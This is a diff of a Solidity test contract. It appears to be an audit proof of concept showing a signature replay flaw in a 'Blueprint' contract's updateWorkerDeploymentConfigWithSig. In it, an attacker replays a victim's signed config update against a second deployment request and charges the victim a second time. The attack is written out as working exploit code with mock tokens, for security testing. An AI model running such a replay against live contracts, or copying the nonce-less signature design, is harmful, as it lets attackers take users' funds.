@@ -3,66 +3,82 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_112_L04_r1 is ExhibitHarness {
-    uint256 constant COST = 1e18;
-    address bob = address(0xB0B);
-    address alice;
+    address internal alice;
+    address internal bob;
+    uint256 internal constant COST = 1e18;
+    string internal constant CFG = "configV1";
+    string internal constant SIG_URL = "app.crestal.network";
 
-    function _setupProtocol() internal {
-        // admin configures payment token and update cost
+    function _adminSetup() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
         blueprint.setUpdateCreateAgentTokenCost(address(mockToken), COST);
+    }
 
-        // victim: alice holds the signing key
-        alice = vm.addr(0xA11CE);
-        mockToken.mint(alice, 2 * COST);
-        vm.prank(alice);
-        mockToken.approve(address(blueprint), 2 * COST);
+    function _aliceCreateAgent() private returns (bytes32 reqA) {
+        mockToken.mint(alice, 10 * COST);
+        vm.startPrank(alice);
+        mockToken.approve(address(blueprint), 10 * COST);
+        reqA = blueprint.createAgentWithToken(projectId, "proposal", dummyAddress, "https://worker", address(mockToken));
+        vm.stopPrank();
+    }
 
-        // alice creates an agent (create cost is 0)
-        vm.prank(alice);
-        blueprint.createAgentWithToken(projectId, "base64Proposal", address(0), "https://server", address(mockToken));
-
-        // worker picks up the deployment request -> status Pickup
-        vm.prank(workerAddress);
-        blueprint.submitDeploymentRequest(projectId, blueprint.getLatestDeploymentRequestID(alice));
+    function _workerPickAndProve(bytes32 req) private {
+        vm.startPrank(workerAddress);
+        blueprint.submitDeploymentRequest(projectId, req);
+        blueprint.submitProofOfDeployment(projectId, req, "proof1");
+        vm.stopPrank();
     }
 
     function exploit() internal override {
+        alice = vm.addr(0xA11CE);
+        bob = vm.addr(0xB0B);
+
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
         _impact("cond_victim_extra_approval", 1);
-
-        _setupProtocol();
-
         _victim(alice);
         _attacker(bob);
         _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        bytes32 reqId = blueprint.getLatestDeploymentRequestID(alice);
+        // ---- realistic state ----
+        _adminSetup();
+        bytes32 reqA = _aliceCreateAgent();
+        _workerPickAndProve(reqA);
 
-        // alice signs her first config update (digest has no nonce)
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, "cfg1", "app.crestal.network");
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-
-        // first (legitimate) update by alice: charged once
+        // Alice's first (legitimate) signed config update -> produces the replayable signature
+        (bytes memory sig,) = generateSignature(projectId, CFG, SIG_URL);
         vm.prank(alice);
-        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), projectId, reqId, "cfg1", sig);
-        assertEq(mockToken.balanceOf(alice), COST, "first update should charge one cost");
+        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), projectId, reqA, CFG, sig);
 
-        // bob replays the exact same signature and arguments while status is still Pickup
-        bool ok = _bypass(
-            "replayUpdateSigDoubleCharge",
-            address(blueprint),
-            abi.encodeCall(
-                BlueprintCore.updateWorkerDeploymentConfigWithSig,
-                (address(mockToken), projectId, reqId, "cfg1", sig)
-            )
+        // ---- try to obtain a SECOND deployment requestID under the SAME project ----
+        vm.prank(alice);
+        blueprint.upgradeProject(projectId);
+        bytes32 reqB;
+        bool created;
+        vm.startPrank(alice);
+        try blueprint.createProjectIDAndDeploymentRequest(projectId, "proposal2", "https://worker") returns (bytes32 r) {
+            reqB = r;
+            created = true;
+        } catch {}
+        vm.stopPrank();
+        assertTrue(created, "cannot create a second deployment request under the same project");
+
+        // worker picks up request B so its status is not Issued
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(projectId, reqB);
+
+        // ---- attack: Bob replays Alice's signature but targets requestID B ----
+        uint256 balBefore = mockToken.balanceOf(alice);
+        bytes memory data = abi.encodeWithSelector(
+            blueprint.updateWorkerDeploymentConfigWithSig.selector,
+            address(mockToken), projectId, reqB, CFG, sig
         );
-        assertTrue(ok, "replay of update signature was rejected");
+        bool ok = _bypass("replaySigOnOtherRequestID", address(blueprint), data);
+        assertTrue(ok, "cross-requestID signature replay was blocked");
 
-        // alice was charged a second time for the same logical update
-        assertEq(mockToken.balanceOf(alice), 0, "alice not double charged on replay");
+        // Alice was charged the update cost for a request she never signed an update for
+        assertEq(mockToken.balanceOf(alice), balBefore - COST, "alice not charged for replayed update on request B");
     }
 }
